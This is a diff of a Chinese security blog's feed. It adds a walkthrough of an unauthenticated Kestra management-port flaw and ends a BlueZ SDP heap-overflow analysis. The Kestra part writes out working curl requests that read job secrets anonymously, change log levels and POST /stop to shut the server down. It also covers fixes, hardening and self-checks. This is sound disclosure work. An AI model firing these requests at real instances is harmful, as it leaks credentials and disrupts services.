+<p>综合来看，默认配置（不带  <code>-C</code> 、不带  <code>--experimental</code> ）下<strong>远程无法单独完成攻击，必须具备本地 bluetooth 组权限，或启用  <code>--experimental</code> </strong>。远端 SDP 查询虽然能进入  <code>sdp_gen_record_pdu()</code> ，但库里正常注册的记录都带 seq 属性，缺口已经被多算出来的余量吸收掉了；只有本地进程或实验性接口才有机会引入单属性畸形记录。</p>
+<p>要凑齐触发条件，至少需要下面两类环境之一：</p>
+<ul>
+<li>bluetoothd 以  <code>-C/--compat</code>  启动（常见于兼容老  <code>sdptool</code>  本地注册 SDP 记录的场景），且攻击者在  <code>bluetooth</code>  组（ <code>/var/run/sdp</code>  为 0660 root:bluetooth）。此时可以先在本地注册畸形记录，再从本机或附近设备发一条 SDP 查询触发；</li>
+<li>bluetoothd 以  <code>--experimental</code>  启动，本地有 D-Bus 访问权限，同时附近有恶意设备在 SDP 响应里返回畸形记录，随后调用  <code>GetServiceRecords</code> 。</li>
+</ul>
+<p>触发后果是 bluetoothd 堆上多写 2 或 3 个内容可控的字节（属性值末尾）。实际最直接的结果是导致 bluetoothd 崩溃重启、蓝牙服务不可用；至于能否进一步利用，还要看具体的堆布局、glibc 分配器状态以及邻近对象。公告里给出的评分是  <code>C:L/I:L/A:H</code> （5.8 分，AV:L），这里也没必要往「远程 RCE」上引申。</p>
+<h2 id="七-修复方向与排查"><a class="anchor" href="#七-修复方向与排查">#</a> 七、修复方向与排查</h2>
+<p>截至 12 月 24 日公告公开时，上游 master 的  <code>lib/bluetooth/sdp.c</code>  最近一次提交还停在 10 月 8 日（ <code>sdp: Prevent integer underflow in string attribute length calculation</code> ），补丁尚未公开。按现有代码，至少要改两处：</p>
+<ul>
+<li>sizing 趟：去掉  <code>if (buf-&gt;buf_size == 0 &amp;&amp; d-&gt;dtd == 0)</code>  里的  <code>d-&gt;dtd == 0</code>  条件，首个属性进来时总要给外层 sequence 头预留 2 字节；同时顶层 SEQ8 提升那句  <code>if (buf-&gt;buf_size &gt; UCHAR_MAX &amp;&amp; d-&gt;dtd == SDP_SEQ8) buf-&gt;buf_size += 1</code>  应该按整个记录的长度判断，而不只针对单个属性。</li>
+<li>写趟：容量检查挪到补头之后，或者按「补头 + 可能提升」后的最终长度再查一次； <code>data_size &gt; UCHAR_MAX</code>  触发提升前也应确认缓冲区够用。</li>
+</ul>
+<p>排查主机风险，直接看 bluetoothd 的启动参数即可：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">systemctl cat bluetooth | grep -i ExecStart</span><br><span class="line">ps -eo args | grep <span class="string">&#x27;[b]luetoothd&#x27;</span></span><br><span class="line">ls -l /var/run/sdp 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+<p>重点检查  <code>ExecStart</code>  里有没有  <code>-C</code> / <code>--compat</code>  或  <code>--experimental</code> ，以及  <code>/var/run/sdp</code>  是否存在。没开  <code>-C</code>  时，本地的  <code>SDP_SVC_REGISTER_REQ</code>  路径是关闭的。日志方面可以留意  <code>journalctl -u bluetooth</code>  里的  <code>Cannot append</code> （ <code>SDPERR</code> ）和 core dump，实际触发时进程会崩在  <code>sdp_append_to_buf</code>  的  <code>memcpy</code> / <code>memmove</code>  上。</p>
+<h2 id="八-小结"><a class="anchor" href="#八-小结">#</a> 八、小结</h2>
+<p>公开描述说对了「2 字节 / 3 字节」和  <code>SEQ8→SEQ16</code>  这两个结果，但有两个关键点没讲透：一是为什么必须「首个属性是 scalar/string」才溢出，原因在于 sizing 趟对 sequence 子项的双算给带 seq 记录留了至少 7 字节余量；二是谁能把畸形记录塞进库里，本地 D-Bus 的  <code>RegisterProfile</code>  被  <code>svclass</code>  检查挡着，真正能构造出触发形态的只有  <code>-C</code>  的 compat unix socket 和  <code>--experimental</code>  的  <code>GetServiceRecords</code> 。把这两层理顺后，CVSS 里标注的  <code>AV:L</code>  就完全合乎逻辑了。</p>
+<p>参考：</p>
+<ul>
+<li>GHSA-63w5-4736-wjq8 / CVE-2026-159595: <span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2Fkdmlzb3JpZXMvR0hTQS02M3c1LTQ3MzYtd2pxOA==">https://github.com/advisories/GHSA-63w5-4736-wjq8</span></li>
+<li>Red Hat: CVE-2026-159595: <span class="exturl" data-url="aHR0cHM6Ly9hY2Nlc3MucmVkaGF0LmNvbS9zZWN1cml0eS9jdmUvQ1ZFLTIwMjYtMTU5NTk1">https://access.redhat.com/security/cve/CVE-2026-159595</span></li>
+<li>BlueZ 源码  <code>lib/bluetooth/sdp.c</code> （文中行号取自 12 月中旬的 master）</li>
+</ul>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-159595</tag>
+        <tag>BlueZ</tag>
+        <tag>SDP</tag>
+        <tag>堆越界</tag>
       </tags>
   </entry>
   <entry>
@@ -2791,6 +2791,87 @@
       </tags>
   </entry>
   <entry>
+    <title>Kestra 1.3.26 的 8081 管理口：匿名读任务凭据，还能把服务停掉</title>
+    <url>/2026/12/29/kestra-1326-management-endpoint-anonymous-worker/</url>
+    <content><![CDATA[<h2 id="8080-回了-4018081-回了-200"><a class="anchor" href="#8080-回了-4018081-回了-200">#</a> 8080 回了 401，8081 回了 200</h2>
+<p>Kestra 的 standalone 进程开两个 HTTP 端口：8080 是 API，8081 是管理端点。按文档加上  <code>kestra.server.basic-auth</code>  之后，匿名访问 8080 的  <code>/api/v1/main/flows</code>  收到 401。同一个进程里，匿名访问 8081 的  <code>/worker</code>  返回 200，响应体里是正在跑的任务，连同它的请求头一起。</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;runningCount&quot;</span>: <span class="number">1</span>,</span><br><span class="line">  <span class="attr">&quot;runnings&quot;</span>: [</span><br><span class="line">    &#123;</span><br><span class="line">      <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;task&quot;</span>,</span><br><span class="line">      <span class="attr">&quot;taskRun&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;namespace&quot;</span>: <span class="string">&quot;security.validation&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;flowId&quot;</span>: <span class="string">&quot;worker_endpoint_disclosure&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;taskId&quot;</span>: <span class="string">&quot;long_running_with_secret&quot;</span></span><br><span class="line">      &#125;,</span><br><span class="line">      <span class="attr">&quot;task&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;io.kestra.plugin.core.http.Request&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;uri&quot;</span>: <span class="string">&quot;http://127.0.0.1:9999/slow&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;headers&quot;</span>: <span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer SAMPLE-TASK-SECRET-91c04d\&quot;,\&quot;X-Api-Key\&quot;:\&quot;***\&quot;&#125;&quot;</span></span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">  ]</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>公告里举的例子是 shell 任务，泄露的是任务配置里的  <code>env</code> 。换成 http.Request 这类插件，泄露的就是请求的  <code>headers</code> 、目标 URL 和插件属性；如果任务里写的是数据库连接串、云厂商的 access key，或者把令牌放在自定义属性里，同样会一字不差地出现在回包里。只要任务在跑，这些字段就在  <code>/worker</code>  的  <code>runnings[].task</code>  里。</p>
+<a id="more"></a>
+<h2 id="默认配置里的三行"><a class="anchor" href="#默认配置里的三行">#</a> 默认配置里的三行</h2>
+<p>1.3.26 的  <code>cli/src/main/resources/application.yml</code>  把管理端口整个打开：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">endpoints:</span></span><br><span class="line">  <span class="attr">all:</span></span><br><span class="line">    <span class="attr">port:</span> <span class="number">8081</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">    <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">health:</span></span><br><span class="line">    <span class="attr">details-visible:</span> <span class="string">ANONYMOUS</span></span><br><span class="line">  <span class="attr">loggers:</span></span><br><span class="line">    <span class="attr">write-sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">env:</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br></pre></td></tr></table></figure>
+<p><code>enabled: true</code>  打开全部端点， <code>sensitive: false</code>  把它们都标成不需要认证。 <code>health.details-visible: ANONYMOUS</code>  让  <code>/health</code>  对匿名返回详细内容； <code>loggers.write-sensitive: false</code>  把修改日志级别的写接口也放开了。</p>
+<p>两个端点类里也各写了一笔：</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="meta">@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">WorkerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="meta">@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">SchedulerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br></pre></td></tr></table></figure>
+<p>Micronaut 的  <code>@Endpoint</code>  默认  <code>sensitive = true</code> ，这两处显式关掉了。管理端口的过滤链和 8080 的  <code>kestra.server.basic-auth</code>  完全独立，要让 8081 也要凭据，得另外配  <code>endpoints.all.basic-auth</code> 。</p>
+<h2 id="匿名能走完的-12-个端点"><a class="anchor" href="#匿名能走完的-12-个端点">#</a> 匿名能走完的 12 个端点</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584324126-m5qvs-k7_fig1_surface.png?v=4" alt="管理口默认暴露面" /></p>
+<p>一次完整探测的返回，1.3.26 默认配置，全部匿名：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET  /worker                      200     32 B</span><br><span class="line">GET  /scheduler                   200     39 B</span><br><span class="line">GET  /env                         200  11675 B</span><br><span class="line">GET  /health                      200    409 B</span><br><span class="line">GET  /loggers                     200  57430 B</span><br><span class="line">GET  /threaddump                  200 120796 B</span><br><span class="line">GET  /routes                      200 102700 B</span><br><span class="line">GET  /info                        200    620 B</span><br><span class="line">GET  /metrics                     200   2466 B</span><br><span class="line">POST /loggers/io.kestra.worker    200      0 B</span><br><span class="line">POST /refresh                     200    125 B</span><br><span class="line">POST /stop                        200     37 B</span><br></pre></td></tr></table></figure>
+<p>没有任务在跑的时候， <code>/worker</code>  的 32 字节是  <code>&#123;&quot;runningCount&quot;:0,&quot;runnings&quot;:[]&#125;</code> ；有任务在跑，才知道里面装的是什么。</p>
+<p><code>/scheduler</code>  在挂了一个 http 触发器之后，返回的是触发器的完整配置：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;schedulableCount&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;schedulable&quot;</span>:[&#123;<span class="attr">&quot;flowId&quot;</span>:<span class="string">&quot;scheduler_leak&quot;</span>,<span class="attr">&quot;namespace&quot;</span>:<span class="string">&quot;security.validation&quot;</span>,<span class="attr">&quot;revision&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;trigger&quot;</span>:&#123;<span class="attr">&quot;id&quot;</span>:<span class="string">&quot;poll&quot;</span>,<span class="attr">&quot;type&quot;</span>:<span class="string">&quot;io.kestra.plugin.core.http.Trigger&quot;</span>,<span class="attr">&quot;interval&quot;</span>:<span class="string">&quot;PT30S&quot;</span>,<span class="attr">&quot;uri&quot;</span>:<span class="string">&quot;http://127.0.0.1:9999/trigger&quot;</span>,<span class="attr">&quot;headers&quot;</span>:<span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer TRIGGER-SECRET-91c04d\&quot;&#125;&quot;</span>&#125;,<span class="attr">&quot;next&quot;</span>:<span class="string">&quot;2026-12-30T06:34:59+08:00&quot;</span>&#125;]&#125;</span><br></pre></td></tr></table></figure>
+<p><code>/loggers</code>  的 GET 返回 57 KB 的 logger 级别表；接着匿名 POST 一下：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> -X POST \</span><br><span class="line">  <span class="string">&#x27;http://127.0.0.1:8081/loggers/io.kestra.worker?level=TRACE&#x27;</span></span><br><span class="line">curl -s http://127.0.0.1:8081/loggers/io.kestra.worker</span><br><span class="line"><span class="comment"># &#123;&quot;configuredLevel&quot;:&quot;TRACE&quot;,&quot;effectiveLevel&quot;:&quot;TRACE&quot;&#125;</span></span><br></pre></td></tr></table></figure>
+<p>运行中的日志级别真的被改了，读回来是 TRACE。 <code>POST /stop</code>  更直接：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -X POST http://127.0.0.1:8081/stop</span><br><span class="line"><span class="comment"># &#123;&quot;message&quot;:&quot;Server shutdown started&quot;&#125;</span></span><br></pre></td></tr></table></figure>
+<p>后面控制台跟着三行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">WARN  command-shutdown io.kestra.cli.AbstractCommand Shutdown signal received. Initiating graceful shutdown.</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown initiated</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown completed</span><br></pre></td></tr></table></figure>
+<p><code>/health</code>  的 details 带 JDBC 地址和数据库版本：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;gracefulShutdown&quot;</span>:&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;activeTasks&quot;</span>:<span class="number">0</span>&#125;&#125;,<span class="attr">&quot;jdbc&quot;</span>:&#123;<span class="attr">&quot;jdbc:h2:file:/var/lib/kestra/data/database&quot;</span>:&#123;<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;database&quot;</span>:<span class="string">&quot;H2&quot;</span>,<span class="attr">&quot;version&quot;</span>:<span class="string">&quot;2.4.240 (2025-09-22)&quot;</span>&#125;&#125;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p><code>/env</code>  有 11675 字节，全部值都被打成了  <code>*****</code> ，只留 121 个属性名，能看到装了哪些东西、用什么前缀配置。 <code>/threaddump</code> （120 KB）、 <code>/routes</code> （102 KB）、 <code>/info</code> （620 B，带 commit  <code>2edfe4bb</code>  和构建号）、 <code>/metrics</code> （2466 B 的指标名清单）都读得到； <code>POST /refresh</code>  返回 125 B，列出重新加载后可配置的键名。</p>
+<p>这些看起来只是 “元信息” 的端点凑在一起，信息量并不小。 <code>/routes</code>  把 8080 那侧所有控制器、方法签名和路径都列了出来，包括没有文档的接口； <code>/threaddump</code>  给出线程名和调用栈，能看到任务执行器的类名、队列实现和版本； <code>/info</code>  直接给出构建号与分支； <code>/env</code>  虽然盖住了值，但属性名足够判断这套部署用的是 H2 还是 Postgres、开了哪些插件、加了哪些自定义配置。对一个只拿到网络入口的访问者来说，这些正好是挑下一步动作的目录。</p>
+<h2 id="复现路径"><a class="anchor" href="#复现路径">#</a> 复现路径</h2>
+<p>任务在跑的时候，配置就躺在  <code>/worker</code>  里。用一个 http.Request 指向本地一个只收不改的端口，让它一直停在 RUNNING：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">id:</span> <span class="string">worker_endpoint_disclosure</span></span><br><span class="line"><span class="attr">namespace:</span> <span class="string">security.validation</span></span><br><span class="line"></span><br><span class="line"><span class="attr">tasks:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">id:</span> <span class="string">long_running_with_secret</span></span><br><span class="line">    <span class="attr">type:</span> <span class="string">io.kestra.plugin.core.http.Request</span></span><br><span class="line">    <span class="attr">uri:</span> <span class="string">http://127.0.0.1:9999/slow</span></span><br><span class="line">    <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">headers:</span></span><br><span class="line">      <span class="attr">Authorization:</span> <span class="string">&quot;Bearer SAMPLE-TASK-SECRET-91c04d&quot;</span></span><br></pre></td></tr></table></figure>
+<p>用 8080 的凭据创建并触发，再用 8081 匿名读回：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  -H <span class="string">&#x27;Content-Type: application/x-yaml&#x27;</span> \</span><br><span class="line">  --data-binary @flow.yml http://127.0.0.1:8080/api/v1/main/flows</span><br><span class="line"></span><br><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  http://127.0.0.1:8080/api/v1/main/executions/security.validation/worker_endpoint_disclosure</span><br><span class="line"></span><br><span class="line">curl -s http://127.0.0.1:8081/worker | grep -o <span class="string">&#x27;Bearer [^&quot;]*&#x27;</span></span><br><span class="line"><span class="comment"># Bearer SAMPLE-TASK-SECRET-91c04d</span></span><br></pre></td></tr></table></figure>
+<p>触发器那条同理：创建 flow 之后不用执行，触发器一注册就出现在  <code>/scheduler</code>  里。</p>
+<p>换一个任务再测一遍：把请求的 body 里写上数据库口令，换用另一组 header（ <code>X-Api-Key</code> 、 <code>db_password</code> ），匿名读  <code>/worker</code>  时这些字段同样原样返回。也就是说泄露的不是某一类任务的特例，而是把整个 Task 序列化出去了。</p>
+<p>这里用的 “慢服务端” 是一个只 accept 不回复的 TCP 监听，http.Request 会一直等到它自己的超时，所以任务在几十秒内都是 RUNNING，足够把  <code>/worker</code>  读一遍。想多留一会儿，把超时调大就行。任务一结束， <code>/worker</code>  的  <code>runnings</code>  就空了，所以读的时机是 “任务正在跑”，不是任务结束之后的执行记录。</p>
+<p>:::note<br />
+ 管理端口只要求 TCP 可达，没有任何来路校验。仓库自带的 Docker Compose 示例把 8081 发布到宿主的 0.0.0.0，容器外面直接就能摸到。<br />
+:::</p>
+<h2 id="修复只换了-3-个文件"><a class="anchor" href="#修复只换了-3-个文件">#</a> 修复只换了 3 个文件</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584327940-xcdaq-k7_fig2_fix.png?v=4" alt="修复提交的三个文件" /></p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">commit 286fa725f1d6802311506ab448f7308e6ae69d1b  fix(system): harden the management endpoint</span><br><span class="line">(cherry picked from commit 64194247be743005029dc412676f252c281af325)</span><br><span class="line"></span><br><span class="line">- Don&#x27;t enable all endpoints but keep only base endpoints enabled</span><br><span class="line">- Restrict endpoints (sensitive: true)</span><br><span class="line">- Avoid ANONYMOUS health details as they leak information</span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/cli/src/main/resources/application.yml</span></span><br><span class="line"> endpoints:</span><br><span class="line">   all:</span><br><span class="line">     port: 8081</span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br><span class="line"><span class="deletion">-    sensitive: false</span></span><br><span class="line">   health:</span><br><span class="line"><span class="deletion">-    details-visible: ANONYMOUS</span></span><br><span class="line"><span class="deletion">-  loggers:</span></span><br><span class="line"><span class="deletion">-    write-sensitive: false</span></span><br><span class="line"><span class="deletion">-  env:</span></span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;worker&quot;)</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;scheduler&quot;)</span></span><br></pre></td></tr></table></figure>
+<p>1.3.51 还顺手补了两段，让指标抓取在默认配置下能用：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">metrics:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line"><span class="attr">prometheus:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br></pre></td></tr></table></figure>
+<p>按 1.3.51 的默认配置再打一遍：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /worker     401  0 B</span><br><span class="line">GET /scheduler  401  0 B</span><br><span class="line">GET /env        404</span><br><span class="line">GET /loggers    404</span><br><span class="line">GET /health     200  &#123;&quot;status&quot;:&quot;UP&quot;&#125;  15 B</span><br><span class="line">GET /metrics    200  2466 B</span><br></pre></td></tr></table></figure>
+<p>修完之后的  <code>/health</code>  只剩 15 字节的  <code>&#123;&quot;status&quot;:&quot;UP&quot;&#125;</code> ，不再带 details，探针读到的还是 200，不会像  <code>sensitive: true</code>  那样把健康检查一起锁死； <code>/metrics</code>  则被显式标回非敏感，保证 Prometheus 抓取不受影响。</p>
+<p>翻一下 tag：1.3.20、1.3.30、1.3.40、1.3.50 的  <code>WorkerEndpoint.java</code>  里那行都是  <code>defaultSensitive = false</code> ，1.3.51 才变；和公告写的范围（&lt;= 1.3.50，修在 1.3.51 / 2.0.18 / 2.1.3）一致。</p>
+<h2 id="加固配置的四种组合"><a class="anchor" href="#加固配置的四种组合">#</a> 加固配置的四种组合</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584332422-3ouy3-k7_fig3_matrix.png?v=4" alt="五种配置下的匿名访问结果" /></p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">配置                                    /worker   /scheduler   /env     /health   /loggers</span><br><span class="line">1.3.26 默认                              200       200        200      200       200</span><br><span class="line">1.3.26 + endpoints.all.basic-auth        401/200   401/200    401/200  401/200   401/200</span><br><span class="line">1.3.26 + endpoints.all.sensitive:true    401       401        401      401       401</span><br><span class="line">1.3.26 + sensitive:true + basic-auth     401/401   401/401    401/401  401/401   401/401</span><br><span class="line">1.3.51 默认                              401       401        404      200       404</span><br></pre></td></tr></table></figure>
+<p><code>401/200</code>  表示匿名 401，带 management 凭据 200。几条记一下：</p>
+<ul>
+<li>只配  <code>endpoints.all.basic-auth</code> ， <code>sensitive</code>  保持默认 false：匿名全 401，带 management 凭据全 200；拿 8080 的 admin 凭据过来还是 401，两套凭据互不相认。</li>
+<li>只配  <code>endpoints.all.sensitive: true</code> ：连  <code>/health</code>  都变成 401，探针会坏。</li>
+<li><code>sensitive: true</code>  再叠 basic-auth：带对的凭据依旧 401。在 1.3.26 上这个组合不可用。</li>
+<li>所以 1.3.26 上能落地的缓解只有两条：把 8081 从公网拿掉，或者只加  <code>endpoints.all.basic-auth</code>  而别动  <code>sensitive</code> 。</li>
+</ul>
+<p>公告给的 CVSS 是 7.5， <code>C:H/I:N/A:N</code> ，只算了泄密。同一套默认配置里， <code>POST /loggers/&#123;name&#125;</code>  能改运行中服务的日志级别（写接口要  <code>loggers.write-sensitive: true</code>  才敏感）， <code>POST /stop</code>  能让整个进程退掉，这两条公告里没有提到。</p>
+<p>想知道自己的实例是不是这样，一条命令就够：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> http://HOST:8081/worker</span><br></pre></td></tr></table></figure>
+<p>回 200 就是匿名能读；回 401 说明管理端口有认证或者已经升到修过的默认配置；连接被拒绝则是 8081 没对外发布。这条请求不带任何凭据，也不会在 8080 的审计或访问日志里留下痕迹。修到 1.3.51 之前，先把 8081 从公网摘掉最省事。</p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-73246</tag>
+        <tag>Kestra</tag>
+        <tag>Micronaut</tag>
+        <tag>管理端口</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>从 from 到 theme，Kotori CVE-2026-160222 的回显与横向利用</title>
     <url>/2026/12/26/kotori-cve-2026-160222-from-eval-400-echo-influxdb-mqtt/</url>
     <content><![CDATA[<h2 id="背景与主要发现"><a class="anchor" href="#背景与主要发现">#</a> 背景与主要发现</h2>
@@ -3064,7 +3145,7 @@
 <figure class="highlight text"><table><tr><td class="code"><pre><span class="line">fixedCheck(expr selector) -&gt; 400 Match failed</span><br><span class="line">fixedCheck(email selector) -&gt; ok passed</span><br><span class="line">vulnerable method, same selector -&gt; ok (matched)</span><br></pre></td></tr></table></figure>
 <p>没升上去之前， <code>DDPRateLimiter.addRule(&#123; name: 'requestLoginTokenForUser', type: 'method', userId: null &#125;, 5, 10000)</code>  只能把速度压到每秒半次，盲注还是能跑完，只是从 0.5 秒变成几分钟。</p>
 <figure class="highlight js"><table><tr><td class="code"><pre><span class="line">DDPRateLimiter.addRule(&#123;</span><br><span class="line">  name: <span class="string">&#x27;requestLoginTokenForUser&#x27;</span>,</span><br><span class="line">  type: <span class="string">&#x27;method&#x27;</span>,</span><br><span class="line">  userId: <span class="literal">null</span>,</span><br><span class="line">&#125;, <span class="number">5</span>, <span class="number">10000</span>);</span><br></pre></td></tr></table></figure>
-<p>自查先看  <code>.meteor/release</code>  和  <code>.meteor/versions</code>  里  <code>accounts-passwordless</code>  的版本：3.1.2 才带这段校验，3.1.1 及以前就是上面这份代码。没装这个包的应用不适用 CVE-2026-162164，但 EJSON 那条（CVE-2026-162163）照样要看 ejson 与 minimongo 的版本。DDP 帧默认不写日志，反代或 WAF 如果记录了 WebSocket 帧，搜  <code>requestLoginTokenForUser</code> 、 <code>$expr</code> 、 <code>__proto__</code>  能找到尝试的痕迹，不过那只是线索，不是证据。</p>
+<p>自查先看  <code>.meteor/release</code>  和  <code>.meteor/versions</code>  里  <code>accounts-passwordless</code>  的版本：3.5.5 的 3.1.1_2 和 3.4.4 的 3.1.0_2 已经带这段校验，3.5.4 的 3.1.1_1 及更早没有；3.1.2 是 Meteor 3.6 起的主线版本。没装这个包的应用不适用 CVE-2026-162164，但 EJSON 那条（CVE-2026-162163）照样要看 ejson 与 minimongo 的版本。DDP 帧默认不写日志，反代或 WAF 如果记录了 WebSocket 帧，搜  <code>requestLoginTokenForUser</code> 、 <code>$expr</code> 、 <code>__proto__</code>  能找到尝试的痕迹，不过那只是线索，不是证据。</p>
 <p>排查时最省事的判断法：同一个方法、同样的参数形状，只换一个谓词，看响应有没有差别。有差别，就说明对象型参数已经走到查询层了。</p>
 ]]></content>
       <categories>
@@ -3692,87 +3773,6 @@
         <tag>CVE-2026-142748</tag>
         <tag>IIS</tag>
         <tag>ASP.NET</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Kestra 1.3.26 的 8081 管理口：匿名读任务凭据，还能把服务停掉</title>
-    <url>/2026/12/29/kestra-1326-management-endpoint-anonymous-worker/</url>
-    <content><![CDATA[<h2 id="8080-回了-4018081-回了-200"><a class="anchor" href="#8080-回了-4018081-回了-200">#</a> 8080 回了 401，8081 回了 200</h2>
-<p>Kestra 的 standalone 进程开两个 HTTP 端口：8080 是 API，8081 是管理端点。按文档加上  <code>kestra.server.basic-auth</code>  之后，匿名访问 8080 的  <code>/api/v1/main/flows</code>  收到 401。同一个进程里，匿名访问 8081 的  <code>/worker</code>  返回 200，响应体里是正在跑的任务，连同它的请求头一起。</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;runningCount&quot;</span>: <span class="number">1</span>,</span><br><span class="line">  <span class="attr">&quot;runnings&quot;</span>: [</span><br><span class="line">    &#123;</span><br><span class="line">      <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;task&quot;</span>,</span><br><span class="line">      <span class="attr">&quot;taskRun&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;namespace&quot;</span>: <span class="string">&quot;security.validation&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;flowId&quot;</span>: <span class="string">&quot;worker_endpoint_disclosure&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;taskId&quot;</span>: <span class="string">&quot;long_running_with_secret&quot;</span></span><br><span class="line">      &#125;,</span><br><span class="line">      <span class="attr">&quot;task&quot;</span>: &#123;</span><br><span class="line">        <span class="attr">&quot;type&quot;</span>: <span class="string">&quot;io.kestra.plugin.core.http.Request&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;uri&quot;</span>: <span class="string">&quot;http://127.0.0.1:9999/slow&quot;</span>,</span><br><span class="line">        <span class="attr">&quot;headers&quot;</span>: <span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer SAMPLE-TASK-SECRET-91c04d\&quot;,\&quot;X-Api-Key\&quot;:\&quot;***\&quot;&#125;&quot;</span></span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">  ]</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
